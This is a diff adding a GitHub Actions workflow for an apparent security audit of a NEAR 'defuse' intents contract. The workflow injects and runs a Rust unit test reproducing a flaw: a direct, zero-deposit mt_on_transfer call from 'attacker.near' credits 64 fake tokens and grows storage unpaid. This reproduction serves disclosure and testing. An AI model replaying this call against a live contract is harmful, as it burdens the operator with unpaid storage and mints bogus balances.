@@ -1,0 +1,130 @@
+name: Audit Defuse Storage Accounting
+
+on:
+  push:
+    branches:
+      - audit/defuse-storage-accounting
+
+permissions:
+  contents: read
+
+jobs:
+  reproduce:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 90
+    env:
+      RUSTFLAGS: "-A warnings"
+    steps:
+      - name: Checkout audit snapshot
+        uses: actions/checkout@v4
+
+      - name: Install system dependencies
+        run: sudo apt-get update && sudo apt-get install -y libudev-dev
+
+      - name: Install Rust
+        uses: actions-rust-lang/setup-rust-toolchain@v1
+        with:
+          cache: false
+
+      - name: Setup Rust cache
+        uses: Swatinem/rust-cache@v2
+        with:
+          cache-all-crates: "true"
+
+      - name: Inject isolated storage-accounting regression
+        shell: bash
+        run: |
+          cat >> contracts/defuse/src/contract/tokens/nep245/deposit.rs <<'RS'
+
+          #[cfg(test)]
+          mod audit_storage_accounting {
+              use super::*;
+              use crate::contract::config::{DefuseConfig, RolesConfig};
+              use defuse_core::fees::{FeesConfig, Pips};
+              use defuse_nep245::{MultiTokenCore, receiver::MultiTokenReceiver};
+              use near_sdk::{
+                  Gas, NearToken,
+                  test_utils::VMContextBuilder,
+                  testing_env,
+              };
+
+              #[test]
+              fn direct_mt_on_transfer_consumes_unpaid_storage() {
+                  let contract_id: AccountId = "intents.near".parse().unwrap();
+                  let attacker_id: AccountId = "attacker.near".parse().unwrap();
+                  // A valid implicit account whose private key is intentionally unknown.
+                  let fake_owner_id: AccountId = "11".repeat(32).parse().unwrap();
+
+                  let mut context = VMContextBuilder::new();
+                  context
+                      .current_account_id(contract_id.clone())
+                      .signer_account_id(attacker_id.clone())
+                      .predecessor_account_id(attacker_id.clone())
+                      .account_balance(NearToken::from_near(10_000))
+                      .prepaid_gas(Gas::from_tgas(300));
+                  testing_env!(context.build());
+
+                  let mut contract = Contract::new(DefuseConfig {
+                      wnear_id: "wrap.near".parse().unwrap(),
+                      fees: FeesConfig {
+                          fee: Pips::ZERO,
+                          fee_collector: contract_id,
+                      },
+                      roles: RolesConfig::default(),
+                  });
+
+                  let before = env::storage_usage();
+                  let token_count = 64usize;
+                  let token_ids: Vec<String> = (0..token_count)
+                      .map(|i| format!("fake-{i:04}-{}", "x".repeat(64)))
+                      .collect();
+                  let raw_input_token_bytes: usize = token_ids.iter().map(String::len).sum();
+
+                  // This is a direct call from an ordinary account. No real MT transfer took
+                  // place and zero deposit is attached, yet the receiver accepts the claim.
+                  let result = MultiTokenReceiver::mt_on_transfer(
+                      &mut contract,
+                      fake_owner_id.clone(),
+                      vec![fake_owner_id.clone(); token_count],
+                      token_ids.clone(),
+                      vec![U128(1); token_count],
+                      String::new(),
+                  );
+
+                  let PromiseOrValue::Value(refunds) = result else {
+                      panic!("unexpected promise result");
+                  };
+                  assert_eq!(refunds, vec![U128(0); token_count]);
+
+                  let after = env::storage_usage();
+                  let growth = after.checked_sub(before).unwrap();
+                  println!(
+                      "AUDIT_STORAGE_GROWTH before={before} after={after} growth={growth} token_count={token_count} raw_token_bytes={raw_input_token_bytes} attached_deposit={}",
+                      env::attached_deposit().as_yoctonear(),
+                  );
+
+                  for token_id in token_ids {
+                      let wrapped = format!("nep245:{attacker_id}:{token_id}");
+                      assert_eq!(
+                          MultiTokenCore::mt_balance_of(
+                              &contract,
+                              fake_owner_id.clone(),
+                              wrapped.clone(),
+                          ),
+                          U128(1),
+                      );
+                      assert_eq!(MultiTokenCore::mt_supply(&contract, wrapped), Some(U128(1)));
+                  }
+
+                  assert_eq!(env::attached_deposit(), NearToken::ZERO);
+                  assert!(growth > 0, "the unauthenticated call must grow persistent storage");
+              }
+          }
+          RS
+
+          cargo fmt --all
+
+      - name: Run isolated unit reproduction
+        run: |
+          cargo test -p defuse --features contract \
+            direct_mt_on_transfer_consumes_unpaid_storage -- --nocapture
